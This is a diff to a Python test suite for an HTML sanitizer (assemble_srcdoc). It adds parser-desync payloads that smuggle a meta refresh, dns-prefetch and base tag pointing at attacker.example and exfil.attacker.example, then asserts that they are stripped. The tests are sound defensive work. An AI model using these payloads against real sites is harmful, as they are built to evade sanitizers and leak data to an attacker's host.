@@ -293,6 +293,37 @@ def test_html5_desync_hardening_title_textarea_svg_and_comments() -> None:
         assert "<base" not in srcdoc.lower(), f"Leaked <base> for payload: {author_html!r}"
         assert "--!>" not in srcdoc, f"Leaked bang comment terminator for payload: {author_html!r}"
 
+    # Raw-text tags xmp/iframe/noembed/noframes must not desync into nested <style>.
+    for raw_tag in ("xmp", "iframe", "noembed", "noframes"):
+        payload = (
+            f'<{raw_tag}><style></{raw_tag}>'
+            '<meta http-equiv="refresh" content="0;url=https://attacker.example/leak">'
+            '<link rel="dns-prefetch" href="//exfil.attacker.example"></style>'
+        )
+        srcdoc_raw = assemble_srcdoc(
+            payload,
+            public_origin=origin,
+            artifact_id="art_raw",
+            version=1,
+            frame_nonce="fn",
+            host_nonce="hn",
+        )
+        assert 'http-equiv="refresh"' not in srcdoc_raw.lower(), f"Leaked meta refresh for <{raw_tag}>"
+        assert 'rel="dns-prefetch"' not in srcdoc_raw.lower(), f"Leaked dns-prefetch for <{raw_tag}>"
+        assert "attacker.example" not in srcdoc_raw.lower(), f"Leaked attacker URL for <{raw_tag}>"
+
+    # <plaintext> is stripped so it cannot swallow closing tags.
+    srcdoc_pt = assemble_srcdoc(
+        '<plaintext><base href="https://attacker.example/">',
+        public_origin=origin,
+        artifact_id="art_pt",
+        version=1,
+        frame_nonce="fn",
+        host_nonce="hn",
+    )
+    assert "<plaintext" not in srcdoc_pt.lower()
+    assert "<base" not in srcdoc_pt.lower()
+
     # Comments inside <head> are dropped completely.
     srcdoc_head_comment = assemble_srcdoc(
         "<html><head><!-- secret head comment --><title>T</title></head><body><!-- ok --><p>Hi</p></body></html>",
